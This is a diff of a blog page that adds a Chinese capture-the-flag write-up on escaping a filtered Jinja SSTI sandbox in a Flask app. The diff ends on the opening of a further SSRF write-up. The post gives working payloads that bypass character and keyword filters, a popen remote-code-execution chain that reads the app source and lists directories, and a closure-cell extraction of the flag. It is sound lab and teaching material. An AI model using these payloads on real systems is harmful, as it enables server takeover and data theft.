@@ -3770,6 +3770,233 @@
     <div class="md-post__meta md-meta">
       <ul class="md-meta__list">
         <li class="md-meta__item">
+          <time datetime="2026-11-30 21:40:00+00:00">2026-11-30</time></li>
+        
+          <li class="md-meta__item">
+            分类于
+            
+              <a href="./" class="md-meta__link">Web</a>, 
+              <a href="../ssti/" class="md-meta__link">SSTI</a></li>
+        
+        
+          
+          <li class="md-meta__item">
+            
+              需要 4 分钟阅读时间
+            
+          </li>
+        
+        
+      </ul>
+      
+    </div>
+  </header>
+  <div class="md-post__content md-typeset">
+    <h2 id="_-jinja-flag"><a class="toclink" href="../../myctf-echo-wall/">回声告白墙 — 不许写 <code>_</code> 的 Jinja 沙箱，从闭包里把 flag 抠出来</a></h2>
+<blockquote>
+<p><strong>题目类型</strong>：Flask SSTI — 字符白名单 + 关键词黑名单 + 过滤器裁剪 + 内存取数</p>
+<p><strong>Flag</strong>：<code>MYCTF{a3a90cee-a5e2-46dc-a9b7-0c1530c6370d}</code></p>
+</blockquote>
+<hr />
+<h3 id="_1"><a class="toclink" href="../../myctf-echo-wall/#_1">题目概述</a></h3>
+<p>页面是一个「告白墙」，下面有个表单，<code>POST /render</code>，字段名 <code>tpl</code>：</p>
+<div class="language-html highlight"><pre><span></span><code><span id="__span-34-1"><a id="__codelineno-34-1" name="__codelineno-34-1" href="#__codelineno-34-1"></a><span class="p">&lt;</span><span class="nt">form</span> <span class="na">method</span><span class="o">=</span><span class="s">"post"</span> <span class="na">action</span><span class="o">=</span><span class="s">"/render"</span><span class="p">&gt;</span>
+</span><span id="__span-34-2"><a id="__codelineno-34-2" name="__codelineno-34-2" href="#__codelineno-34-2"></a>  <span class="p">&lt;</span><span class="nt">textarea</span> <span class="na">id</span><span class="o">=</span><span class="s">"tpl"</span> <span class="na">name</span><span class="o">=</span><span class="s">"tpl"</span><span class="p">&gt;&lt;/</span><span class="nt">textarea</span><span class="p">&gt;</span>
+</span><span id="__span-34-3"><a id="__codelineno-34-3" name="__codelineno-34-3" href="#__codelineno-34-3"></a>  <span class="p">&lt;</span><span class="nt">button</span> <span class="na">type</span><span class="o">=</span><span class="s">"submit"</span><span class="p">&gt;</span>贴上去<span class="p">&lt;/</span><span class="nt">button</span><span class="p">&gt;</span>
+</span><span id="__span-34-4"><a id="__codelineno-34-4" name="__codelineno-34-4" href="#__codelineno-34-4"></a><span class="p">&lt;/</span><span class="nt">form</span><span class="p">&gt;</span>
+</span></code></pre></div>
+<p><strong>有 <code>tpl</code> 进模板的习惯性怀疑，先发 <code>{{ 1 }}</code>。返回 <code>1</code>——确认为模板注入。</strong></p>
+<p>但 <code>{{ 7*7 }}</code> 直接回 <code>rejected: template violates whitelist</code>。<strong>能进模板，但前面挂了过滤。</strong></p>
+<p>这题的难点不在“找到 SSTI”，而在于它同时叠了四层限制，还把 flag 从文件里搬进了内存。</p>
+<hr />
+<h3 id="_2"><a class="toclink" href="../../myctf-echo-wall/#_2">解题过程</a></h3>
+<h4 id="step-1-payload"><a class="toclink" href="../../myctf-echo-wall/#step-1-payload">Step 1：先探，别急着写 payload</a></h4>
+<p><strong>第一层是字符白名单。逐字符发过去，看哪些能过：</strong></p>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-35-1"><a id="__codelineno-35-1" name="__codelineno-35-1" href="#__codelineno-35-1"></a><span class="kn">import</span><span class="w"> </span><span class="nn">requests</span>
+</span><span id="__span-35-2"><a id="__codelineno-35-2" name="__codelineno-35-2" href="#__codelineno-35-2"></a>
+</span><span id="__span-35-3"><a id="__codelineno-35-3" name="__codelineno-35-3" href="#__codelineno-35-3"></a><span class="n">url</span> <span class="o">=</span> <span class="s2">"http://&lt;HOST&gt;:&lt;PORT&gt;/render"</span>
+</span><span id="__span-35-4"><a id="__codelineno-35-4" name="__codelineno-35-4" href="#__codelineno-35-4"></a>
+</span><span id="__span-35-5"><a id="__codelineno-35-5" name="__codelineno-35-5" href="#__codelineno-35-5"></a><span class="n">allow</span><span class="p">,</span> <span class="n">denied</span> <span class="o">=</span> <span class="p">[],</span> <span class="p">[]</span>
+</span><span id="__span-35-6"><a id="__codelineno-35-6" name="__codelineno-35-6" href="#__codelineno-35-6"></a><span class="k">for</span> <span class="n">code</span> <span class="ow">in</span> <span class="nb">range</span><span class="p">(</span><span class="mi">32</span><span class="p">,</span> <span class="mi">127</span><span class="p">):</span>
+</span><span id="__span-35-7"><a id="__codelineno-35-7" name="__codelineno-35-7" href="#__codelineno-35-7"></a>    <span class="n">ch</span> <span class="o">=</span> <span class="nb">chr</span><span class="p">(</span><span class="n">code</span><span class="p">)</span>
+</span><span id="__span-35-8"><a id="__codelineno-35-8" name="__codelineno-35-8" href="#__codelineno-35-8"></a>    <span class="n">r</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="p">{</span><span class="s2">"tpl"</span><span class="p">:</span> <span class="n">ch</span><span class="p">},</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">10</span><span class="p">)</span>
+</span><span id="__span-35-9"><a id="__codelineno-35-9" name="__codelineno-35-9" href="#__codelineno-35-9"></a>    <span class="k">if</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">"rejected"</span><span class="p">):</span>
+</span><span id="__span-35-10"><a id="__codelineno-35-10" name="__codelineno-35-10" href="#__codelineno-35-10"></a>        <span class="n">denied</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">ch</span><span class="p">)</span>
+</span><span id="__span-35-11"><a id="__codelineno-35-11" name="__codelineno-35-11" href="#__codelineno-35-11"></a>    <span class="k">else</span><span class="p">:</span>
+</span><span id="__span-35-12"><a id="__codelineno-35-12" name="__codelineno-35-12" href="#__codelineno-35-12"></a>        <span class="n">allow</span><span class="o">.</span><span class="n">append</span><span class="p">(</span><span class="n">ch</span><span class="p">)</span>
+</span><span id="__span-35-13"><a id="__codelineno-35-13" name="__codelineno-35-13" href="#__codelineno-35-13"></a>
+</span><span id="__span-35-14"><a id="__codelineno-35-14" name="__codelineno-35-14" href="#__codelineno-35-14"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"允许:"</span><span class="p">,</span> <span class="s2">""</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">allow</span><span class="p">))</span>
+</span><span id="__span-35-15"><a id="__codelineno-35-15" name="__codelineno-35-15" href="#__codelineno-35-15"></a><span class="nb">print</span><span class="p">(</span><span class="s2">"拒绝:"</span><span class="p">,</span> <span class="s2">""</span><span class="o">.</span><span class="n">join</span><span class="p">(</span><span class="n">denied</span><span class="p">))</span>
+</span></code></pre></div>
+<p>结果：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-36-1"><a id="__codelineno-36-1" name="__codelineno-36-1" href="#__codelineno-36-1"></a>允许:  "%'()+,./0123456789:=ABCDEFGHIJKLMNOPQRSTUVWXYZ[]abcdefghijklmnopqrstuvwxyz{|}~
+</span><span id="__span-36-2"><a id="__codelineno-36-2" name="__codelineno-36-2" href="#__codelineno-36-2"></a>拒绝: !#$&amp;*-;&lt;&gt;?@\^_`
+</span></code></pre></div>
+<p><strong>关键四个字：<code>_</code> 被拒。</strong></p>
+<p>这就意味着 <code>__class__</code>、<code>__globals__</code>、<code>__closure__</code> 全部写不出来。同时 <code>*</code>、<code>-</code>、<code>;</code>、<code>&amp;</code> 也被拒——后面执行系统命令会很难受。</p>
+<p><strong>踩坑提醒：第一次我把 url 写成了 <code>/</code>，结果 95 个字符全部“允许”。</strong>因为 <code>POST /</code> 返回的是 405 页面，正文不以 <code>rejected</code> 开头，判断逻辑把所有异常都当成了通过。<strong>探针要先看 <code>r.status_code</code>，别只看 <code>startswith</code>。</strong></p>
+<h4 id="step-2"><a class="toclink" href="../../myctf-echo-wall/#step-2">Step 2：关键词黑名单，和“不存在”是两回事</a></h4>
+<p>字符合法不代表词合法。发 <code>{{ 词 }}</code> 看返回，但这里有个坑：</p>
+<p><strong><code>{{ 不存在的名字 }}</code> 在 Jinja 里输出空串，不报错。</strong>所以“空”不能当“可用”，要用 <code>is defined</code> 测试：</p>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-37-1"><a id="__codelineno-37-1" name="__codelineno-37-1" href="#__codelineno-37-1"></a><span class="k">for</span> <span class="n">w</span> <span class="ow">in</span> <span class="p">[</span><span class="s2">"class"</span><span class="p">,</span><span class="s2">"mro"</span><span class="p">,</span><span class="s2">"subclasses"</span><span class="p">,</span><span class="s2">"globals"</span><span class="p">,</span><span class="s2">"builtins"</span><span class="p">,</span><span class="s2">"self"</span><span class="p">,</span><span class="s2">"config"</span><span class="p">,</span><span class="s2">"request"</span><span class="p">,</span><span class="s2">"sys"</span><span class="p">,</span><span class="s2">"popen"</span><span class="p">,</span><span class="s2">"flag"</span><span class="p">]:</span>
+</span><span id="__span-37-2"><a id="__codelineno-37-2" name="__codelineno-37-2" href="#__codelineno-37-2"></a>    <span class="n">r</span> <span class="o">=</span> <span class="n">requests</span><span class="o">.</span><span class="n">post</span><span class="p">(</span><span class="n">url</span><span class="p">,</span> <span class="n">data</span><span class="o">=</span><span class="p">{</span><span class="s2">"tpl"</span><span class="p">:</span> <span class="s2">"{{ </span><span class="si">%s</span><span class="s2"> is defined }}"</span> <span class="o">%</span> <span class="n">w</span><span class="p">},</span> <span class="n">timeout</span><span class="o">=</span><span class="mi">10</span><span class="p">)</span>
+</span><span id="__span-37-3"><a id="__codelineno-37-3" name="__codelineno-37-3" href="#__codelineno-37-3"></a>    <span class="n">t</span> <span class="o">=</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span>
+</span><span id="__span-37-4"><a id="__codelineno-37-4" name="__codelineno-37-4" href="#__codelineno-37-4"></a>    <span class="k">if</span> <span class="n">t</span><span class="o">.</span><span class="n">startswith</span><span class="p">(</span><span class="s2">"rejected"</span><span class="p">):</span>
+</span><span id="__span-37-5"><a id="__codelineno-37-5" name="__codelineno-37-5" href="#__codelineno-37-5"></a>        <span class="nb">print</span><span class="p">(</span><span class="s2">"黑名单 "</span><span class="p">,</span> <span class="n">w</span><span class="p">)</span>
+</span><span id="__span-37-6"><a id="__codelineno-37-6" name="__codelineno-37-6" href="#__codelineno-37-6"></a>    <span class="k">elif</span> <span class="n">t</span> <span class="o">==</span> <span class="s2">"True"</span><span class="p">:</span>
+</span><span id="__span-37-7"><a id="__codelineno-37-7" name="__codelineno-37-7" href="#__codelineno-37-7"></a>        <span class="nb">print</span><span class="p">(</span><span class="s2">"存在   "</span><span class="p">,</span> <span class="n">w</span><span class="p">)</span>
+</span><span id="__span-37-8"><a id="__codelineno-37-8" name="__codelineno-37-8" href="#__codelineno-37-8"></a>    <span class="k">elif</span> <span class="n">t</span> <span class="o">==</span> <span class="s2">"False"</span><span class="p">:</span>
+</span><span id="__span-37-9"><a id="__codelineno-37-9" name="__codelineno-37-9" href="#__codelineno-37-9"></a>        <span class="nb">print</span><span class="p">(</span><span class="s2">"不存在 "</span><span class="p">,</span> <span class="n">w</span><span class="p">)</span>
+</span></code></pre></div>
+<p>结果非常干净：</p>
+<ul>
+<li><strong>黑名单</strong>：<code>class mro subclasses globals builtins import modules eval exec open system popen subprocess getattr setattr config lipsum cycler joiner namespace environ flag sys</code></li>
+<li><strong>存在</strong>：只有 <code>self</code></li>
+<li>其余全部不存在</li>
+</ul>
+<p><strong>这是出题人故意的</strong>：源码里 <code>env.globals.clear()</code>，Jinja 自带的 <code>range</code>、<code>dict</code>、<code>lipsum</code>、<code>cycler</code> 全没了；<code>request</code>、<code>config</code> 是 Flask 注入的，但他用的是裸 <code>Environment</code>，压根没有。</p>
+<p><strong>入口只剩一个：<code>self</code>，类型是 <code>TemplateReference</code>。</strong></p>
+<h4 id="step-3"><a class="toclink" href="../../myctf-echo-wall/#step-3">Step 3：三件套——造下划线、拆黑名单、绕属性访问</a></h4>
+<p><strong>① <code>_</code> 用格式化生成</strong></p>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-38-1"><a id="__codelineno-38-1" name="__codelineno-38-1" href="#__codelineno-38-1"></a><span class="s1">'</span><span class="si">%c</span><span class="s1">'</span> <span class="o">%</span> <span class="mi">95</span>        <span class="c1"># '_'</span>
+</span></code></pre></div>
+<p><code>95</code> 是下划线的 ASCII 码。<strong>过滤器只查源文本有没有 <code>_</code>，管不到运行时算出来的值。</strong></p>
+<p><strong>② 黑名单词用 <code>~</code> 拆开</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-39-1"><a id="__codelineno-39-1" name="__codelineno-39-1" href="#__codelineno-39-1"></a>'%c%ccl'~'ass%c%c'    →  __class__（源文本里没有连续的 class）
+</span></code></pre></div>
+<p><strong>③ 属性访问用 <code>[]</code>，它会回退到 <code>getattr</code></strong></p>
+<p>Jinja 的 <code>obj['x']</code> 先按字典取，取不到就 <code>getattr(obj, 'x')</code>，所以 <code>self[__class__]</code> 等价于 <code>self.__class__</code>。</p>
+<p>三条合起来，<code>__class__</code> 就能写成：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-40-1"><a id="__codelineno-40-1" name="__codelineno-40-1" href="#__codelineno-40-1"></a>{{ self[('%c%ccl'~'ass%c%c') % (95,95,95,95)] }}
+</span></code></pre></div>
+<p>返回 <code>&lt;class 'jinja2.runtime.TemplateReference'&gt;</code>。</p>
+<h4 id="step-4-self"><a class="toclink" href="../../myctf-echo-wall/#step-4-self">Step 4：从 self 摸回模块</a></h4>
+<p><code>TemplateReference</code> 定义在 <code>jinja2/runtime.py</code>，所以它的 <code>__init__.__globals__</code> 就是那个模块的全局字典：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-41-1"><a id="__codelineno-41-1" name="__codelineno-41-1" href="#__codelineno-41-1"></a>{{ self[('%c%ccl'~'ass%c%c')%(95,95,95,95)][('%c%c'~'in'~'it%c%c')%(95,95,95,95)][('%c%c'~'glob'~'als%c%c')%(95,95,95,95)]|list|join(',') }}
+</span></code></pre></div>
+<p>返回：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-42-1"><a id="__codelineno-42-1" name="__codelineno-42-1" href="#__codelineno-42-1"></a>__name__,__doc__,__package__,__loader__,__spec__,__file__,__cached__,__builtins__,functools,sys,...
+</span></code></pre></div>
+<p><strong><code>__builtins__</code> 和 <code>sys</code> 都在。</strong>沙箱清得掉模板全局，清不掉 Python 模块自带的 <code>__builtins__</code>。</p>
+<p><strong>踩坑：一开始我走的是 <code>self.__class__.__context__</code>，一直返回空。</strong>原因是 <code>TemplateReference</code> 用 <code>__slots__</code> 且属性名是 <code>__context</code>，类内双下划线会被 name mangling 成 <code>_TemplateReference__context</code>，外部用 <code>__context__</code> 根本找不到。<strong>改走 <code>__init__.__globals__</code> 更稳——任何类的构造函数都能带你回它的出生模块。</strong></p>
+<h4 id="step-5rce-flag"><a class="toclink" href="../../myctf-echo-wall/#step-5rce-flag">Step 5：RCE 链，顺便确认 flag 不在文件里</a></h4>
+<p>有了 <code>__builtins__</code>，就能导入模块；但更直接的是找 <code>os._wrap_close</code>，它的 <code>__globals__</code> 就是 os 模块，<code>popen</code> 直接可用。</p>
+<p><strong>下标必须现查，不能抄：</strong></p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-43-1"><a id="__codelineno-43-1" name="__codelineno-43-1" href="#__codelineno-43-1"></a>{{ ''[__class__][__mro__][1][__subclasses__]()|list|join(',') }}
+</span></code></pre></div>
+<p>把这串按逗号切开，遍历找 <code>_wrap_close</code>：</p>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-44-1"><a id="__codelineno-44-1" name="__codelineno-44-1" href="#__codelineno-44-1"></a><span class="n">subs</span> <span class="o">=</span> <span class="n">r</span><span class="o">.</span><span class="n">text</span><span class="o">.</span><span class="n">split</span><span class="p">(</span><span class="s2">","</span><span class="p">)</span>
+</span><span id="__span-44-2"><a id="__codelineno-44-2" name="__codelineno-44-2" href="#__codelineno-44-2"></a><span class="k">for</span> <span class="n">i</span><span class="p">,</span> <span class="n">name</span> <span class="ow">in</span> <span class="nb">enumerate</span><span class="p">(</span><span class="n">subs</span><span class="p">):</span>
+</span><span id="__span-44-3"><a id="__codelineno-44-3" name="__codelineno-44-3" href="#__codelineno-44-3"></a>    <span class="k">if</span> <span class="s2">"_wrap_close"</span> <span class="ow">in</span> <span class="n">name</span><span class="p">:</span>
+</span><span id="__span-44-4"><a id="__codelineno-44-4" name="__codelineno-44-4" href="#__codelineno-44-4"></a>        <span class="nb">print</span><span class="p">(</span><span class="n">i</span><span class="p">,</span> <span class="n">name</span><span class="p">)</span>      <span class="c1"># 靶场是 141</span>
+</span></code></pre></div>
+<p>然后：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-45-1"><a id="__codelineno-45-1" name="__codelineno-45-1" href="#__codelineno-45-1"></a>''[__class__][__mro__][1][__subclasses__]()[141][__init__][__globals__][('po'~'pen')]('ls /')[('read')]()
+</span></code></pre></div>
+<p><code>popen</code> 也是黑名单词，所以要拆成 <code>'po'~'pen'</code>；命令里如果带 <code>flag</code>，同样要拆成 <code>'cat /fl'~'ag'</code>。</p>
+<p>执行 <code>ls /</code> 只看到系统目录，<code>ls /app</code> 只有一个 <code>app.py</code>，<code>env</code> 里也没有 flag，<code>cat /flag</code> 返回空。</p>
+<p><strong>三步都空，说明 flag 根本不是文件。</strong></p>
+<h4 id="step-6flag"><a class="toclink" href="../../myctf-echo-wall/#step-6flag">Step 6：读源码，flag 在闭包里</a></h4>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-46-1"><a id="__codelineno-46-1" name="__codelineno-46-1" href="#__codelineno-46-1"></a>[('po'~'pen')]('cat /app/app.py')[('read')]()
+</span></code></pre></div>
+<p>源码开头就把设计写明白了：</p>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-47-1"><a id="__codelineno-47-1" name="__codelineno-47-1" href="#__codelineno-47-1"></a><span class="n">SECRET_FILE</span> <span class="o">=</span> <span class="s2">"/run/secret"</span>
+</span><span id="__span-47-2"><a id="__codelineno-47-2" name="__codelineno-47-2" href="#__codelineno-47-2"></a>
+</span><span id="__span-47-3"><a id="__codelineno-47-3" name="__codelineno-47-3" href="#__codelineno-47-3"></a><span class="k">with</span> <span class="nb">open</span><span class="p">(</span><span class="n">SECRET_FILE</span><span class="p">,</span> <span class="s2">"r"</span><span class="p">,</span> <span class="n">encoding</span><span class="o">=</span><span class="s2">"utf-8"</span><span class="p">)</span> <span class="k">as</span> <span class="n">fh</span><span class="p">:</span>
+</span><span id="__span-47-4"><a id="__codelineno-47-4" name="__codelineno-47-4" href="#__codelineno-47-4"></a>    <span class="n">_secret</span> <span class="o">=</span> <span class="n">fh</span><span class="o">.</span><span class="n">read</span><span class="p">()</span><span class="o">.</span><span class="n">strip</span><span class="p">()</span>
+</span><span id="__span-47-5"><a id="__codelineno-47-5" name="__codelineno-47-5" href="#__codelineno-47-5"></a><span class="n">os</span><span class="o">.</span><span class="n">remove</span><span class="p">(</span><span class="n">SECRET_FILE</span><span class="p">)</span>          <span class="c1"># 读完就删文件</span>
+</span><span id="__span-47-6"><a id="__codelineno-47-6" name="__codelineno-47-6" href="#__codelineno-47-6"></a>
+</span><span id="__span-47-7"><a id="__codelineno-47-7" name="__codelineno-47-7" href="#__codelineno-47-7"></a><span class="k">def</span><span class="w"> </span><span class="nf">_make_letter</span><span class="p">(</span><span class="n">secret</span><span class="p">):</span>
+</span><span id="__span-47-8"><a id="__codelineno-47-8" name="__codelineno-47-8" href="#__codelineno-47-8"></a>    <span class="k">def</span><span class="w"> </span><span class="nf">_letter</span><span class="p">():</span>
+</span><span id="__span-47-9"><a id="__codelineno-47-9" name="__codelineno-47-9" href="#__codelineno-47-9"></a>        <span class="o">...</span>
+</span><span id="__span-47-10"><a id="__codelineno-47-10" name="__codelineno-47-10" href="#__codelineno-47-10"></a>        <span class="k">return</span> <span class="n">Response</span><span class="p">(</span><span class="n">secret</span><span class="p">,</span> <span class="o">...</span><span class="p">)</span>    <span class="c1"># 只通过闭包返回</span>
+</span><span id="__span-47-11"><a id="__codelineno-47-11" name="__codelineno-47-11" href="#__codelineno-47-11"></a>    <span class="k">return</span> <span class="n">_letter</span>
+</span><span id="__span-47-12"><a id="__codelineno-47-12" name="__codelineno-47-12" href="#__codelineno-47-12"></a>
+</span><span id="__span-47-13"><a id="__codelineno-47-13" name="__codelineno-47-13" href="#__codelineno-47-13"></a><span class="n">_letter</span> <span class="o">=</span> <span class="n">_make_letter</span><span class="p">(</span><span class="n">_secret</span><span class="p">)</span>
+</span><span id="__span-47-14"><a id="__codelineno-47-14" name="__codelineno-47-14" href="#__codelineno-47-14"></a><span class="k">del</span> <span class="n">_secret</span>                     <span class="c1"># 连名字都删了</span>
+</span></code></pre></div>
+<p><strong>文件删了，模块级名字也删了，但闭包 cell 还引用着那个字符串。</strong>所以只能从内存里取：</p>
+<div class="language-text highlight"><pre><span></span><code><span id="__span-48-1"><a id="__codelineno-48-1" name="__codelineno-48-1" href="#__codelineno-48-1"></a>self[__class__][__init__][__globals__][__builtins__][__import__]('__main__')['_letter'][__closure__][0][cell_contents]
+</span></code></pre></div>
+<p>对应 Python 就是：</p>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-49-1"><a id="__codelineno-49-1" name="__codelineno-49-1" href="#__codelineno-49-1"></a><span class="n">TemplateReference</span><span class="o">.</span><span class="fm">__init__</span><span class="o">.</span><span class="vm">__globals__</span><span class="p">[</span><span class="s2">"__builtins__"</span><span class="p">][</span><span class="s2">"__import__"</span><span class="p">](</span><span class="s2">"__main__"</span><span class="p">)[</span><span class="s2">"_letter"</span><span class="p">]</span><span class="o">.</span><span class="vm">__closure__</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span><span class="o">.</span><span class="n">cell_contents</span>
+</span></code></pre></div>
+<p>flag 到手。</p>
+<h4 id="step-7-del"><a class="toclink" href="../../myctf-echo-wall/#step-7-del">Step 7：为什么 <code>del</code> 删不掉</a></h4>
+<div class="language-python highlight"><pre><span></span><code><span id="__span-50-1"><a id="__codelineno-50-1" name="__codelineno-50-1" href="#__codelineno-50-1"></a><span class="n">x</span> <span class="o">=</span> <span class="s2">"flag</span><span class="si">{test}</span><span class="s2">"</span>
+</span><span id="__span-50-2"><a id="__codelineno-50-2" name="__codelineno-50-2" href="#__codelineno-50-2"></a><span class="k">def</span><span class="w"> </span><span class="nf">f</span><span class="p">():</span>
+</span><span id="__span-50-3"><a id="__codelineno-50-3" name="__codelineno-50-3" href="#__codelineno-50-3"></a>    <span class="k">return</span> <span class="n">x</span>
+</span><span id="__span-50-4"><a id="__codelineno-50-4" name="__codelineno-50-4" href="#__codelineno-50-4"></a>
+</span><span id="__span-50-5"><a id="__codelineno-50-5" name="__codelineno-50-5" href="#__codelineno-50-5"></a><span class="k">del</span> <span class="n">x</span>                                      <span class="c1"># 删模块级名字</span>
+</span><span id="__span-50-6"><a id="__codelineno-50-6" name="__codelineno-50-6" href="#__codelineno-50-6"></a><span class="nb">print</span><span class="p">(</span><span class="n">f</span><span class="o">.</span><span class="vm">__closure__</span><span class="p">[</span><span class="mi">0</span><span class="p">]</span><span class="o">.</span><span class="n">cell_contents</span><span class="p">)</span>      <span class="c1"># 还能读</span>
+</span></code></pre></div>
+<p><code>del x</code> 只是从模块字典里去掉“x 这个名字”，<strong>变量指向的对象没消失</strong>——闭包的 cell 还引用着它。引用计数不为零，对象就活着。</p>
+<p>出题人就是利用这点：让文件消失、名字消失，但值留在 <code>_letter.__closure__[0].cell_contents</code> 里。</p>
+<hr />
+<h3 id="_3"><a class="toclink" href="../../myctf-echo-wall/#_3">踩过的坑</a></h3>
+<details class="note">
+<summary>这题我踩的五个坑</summary>
+<p><strong>① POST 到首页，95 个字符全“通过”</strong></p>
+<p><code>/render</code> 才是视图地址，<code>POST /</code> 返回 405，正文不以 <code>rejected</code> 开头，判断逻辑全线失效。<strong>探测脚本先打印 <code>status_code</code>。</strong></p>
+<p><strong>② 把“输出空”当成“可用”</strong></p>
+<p>Jinja 的 Undefined 直接渲染就是空串，不报错。<strong>判断存在性必须用 <code>is defined</code>。</strong></p>
+<p><strong>③ 走 <code>self.__class__.__context__</code></strong></p>
+<p><code>TemplateReference</code> 的 <code>__context</code> 是私有属性，name mangling 之后叫 <code>_TemplateReference__context</code>。<strong>外部访问不到，换 <code>__init__.__globals__</code>。</strong></p>
+<p><strong>④ 以为 <code>{{ctx}}</code> 会替换变量</strong></p>
+<p><code>"{{ctx}}"</code> 是普通字符串，Python 不替换。要么 <code>"{{ " + ctx + " }}"</code>，要么 f-string 写成 <code>f"{{{{ {ctx} }}}}"</code>（四个大括号）。<strong>用 <code>+</code> 最不容易错。</strong></p>
+<p><strong>⑤ 把字典当对象、把函数当属性</strong></p>
+<p><code>__builtins__</code> 是字典，用 <code>['__import__']</code>；<code>__import__</code> 是函数，必须 <code>('__main__')</code> 调用。<strong>容器用 <code>[]</code>、属性用 <code>.</code>、函数带 <code>()</code></strong>——写成 <code>.__import__.__main__</code> 语法上就错了。</p>
+</details>
+<hr />
+<h3 id="_4"><a class="toclink" href="../../myctf-echo-wall/#_4">总结</a></h3>
+<table>
+<thead>
+<tr>
+<th>层</th>
+<th>拦的是什么</th>
+<th>绕法</th>
+</tr>
+</thead>
+<tbody>
+<tr>
+<td>字符白名单</td>
+<td><code>_ - * ; &amp; &lt; &gt;</code> 反引号</td>
+<td><code>'%c' % 95</code> 现场生成</td>
+</tr>
+<tr>
+<td>关键词黑名单</td>
+<td><code>class mro globals builtins popen flag sys modules</code></td>
+<td><code>~</code> 拆词，<code>'glob'~'als'</code></td>
+</tr>
+<tr>
+<td>删掉 <code>attr</code> 过滤器</td>
+<td>常规属性访问</td>
+<td><code>obj['x']</code> 回退 <code>getattr</code></td>
+</tr>
+<tr>
+<td><code>env.globals.clear()</code></td>
+<td>模板全局全没了</td>
+<td>只剩 <code>self</code>，从类回模块</td>
+</tr>
+<tr>
+<td>flag 删文件</td>
+<td>文件读取 / 命令执行</td>
+<td><code>__closure__[0].cell_contents</code></td>
+</tr>
+</tbody>
+</table>
+<p>一句话：<strong>沙箱能清掉模板上下文，清不掉 Python 对象图；flag 能删掉文件和名字，删不掉闭包里的引用。</strong></p>
+    
+    
+  </div>
+</article>
+      
+        <article class="md-post md-post--excerpt">
+  <header class="md-post__header">
+    
+    <div class="md-post__meta md-meta">
+      <ul class="md-meta__list">
+        <li class="md-meta__item">
           <time datetime="2026-11-24 22:00:00+00:00">2026-11-24</time></li>
         
           <li class="md-meta__item">
@@ -3802,32 +4029,32 @@
 <h3 id="_1"><a class="toclink" href="../../mingyuebei-jinghua-shuiyue/#_1">题目概述</a></h3>
 <p>页面叫「镜花水月」，输入一个网址，服务器替你去“观景”。</p>
 <p>文案里有两句关键的话：</p>
-<div class="language-text highlight"><pre><span></span><code><span id="__span-45-1"><a id="__codelineno-45-1" name="__codelineno-45-1" href="#__codelineno-45-1"></a>园中景致，皆由「览胜使」代为观之   ← 服务器替你请求（SSRF）
-</span><span id="__span-45-2"><a id="__codelineno-45-2" name="__codelineno-45-2" href="#__codelineno-45-2"></a>览胜使只替你看「外头」的景致；园内深处，非请莫入   ← 内网不能直接访问
-</span><span id="__span-45-3"><a id="__codelineno-45-3" name="__codelineno-45-3" href="#__codelineno-45-3"></a>输入框提示：http://example.com/ 或 gopher://...   ← 直接把答案写在占位符里
+<div class="language-text highlight"><pre><span></span><code><span id="__span-30-1"><a id="__codelineno-30-1" name="__codelineno-30-1" href="#__codelineno-30-1"></a>园中景致，皆由「览胜使」代为观之   ← 服务器替你请求（SSRF）
+</span><span id="__span-30-2"><a id="__codelineno-30-2" name="__codelineno-30-2" href="#__codelineno-30-2"></a>览胜使只替你看「外头」的景致；园内深处，非请莫入   ← 内网不能直接访问
+</span><span id="__span-30-3"><a id="__codelineno-30-3" name="__codelineno-30-3" href="#__codelineno-30-3"></a>输入框提示：http://example.com/ 或 gopher://...   ← 直接把答案写在占位符里
 </span></code></pre></div>
 <p><strong>输入框的 placeholder 里就有 <code>gopher://</code>——出题人几乎是在提示了。</strong></p>
 <hr />
 <h3 id="_2"><a class="toclink" href="../../mingyuebei-jinghua-shuiyue/#_2">解题过程</a></h3>
 <h4 id="step-1-ssrf"><a class="toclink" href="../../mingyuebei-jinghua-shuiyue/#step-1-ssrf">Step 1：确认是 SSRF，并找到过滤点</a></h4>
 <p><strong>源码里的请求逻辑：</strong></p>
-<div class="language-javascript highlight"><pre><span></span><code><span id="__span-46-1"><a id="__codelineno-46-1" name="__codelineno-46-1" href="#__codelineno-46-1"></a><span class="nx">fetch</span><span class="p">(</span><span class="s1">'/api/preview?url='</span><span class="w"> </span><span class="o">+</span><span class="w"> </span><span class="nb">encodeURIComponent</span><span class="p">(</span><span class="nx">url</span><span class="p">))</span>
-</span><span id="__span-46-2"><a id="__codelineno-46-2" name="__codelineno-46-2" href="#__codelineno-46-2"></a><span class="w">  </span><span class="p">.</span><span class="nx">then</span><span class="p">(</span><span class="nx">r</span><span class="w"> </span><span class="p">=&gt;</span><span class="w"> </span><span class="nx">r</span><span class="p">.</span><span class="nx">json</span><span class="p">().</span><span class="nx">then</span><span class="p">(</span><span class="nx">j</span><span class="w"> </span><span class="p">=&gt;</span><span class="w"> </span><span class="p">({</span><span class="nx">s</span><span class="o">:</span><span class="w"> </span><span class="nx">r</span><span class="p">.</span><span class="nx">status</span><span class="p">,</span><span class="w"> </span><span class="nx">j</span><span class="p">})))</span>
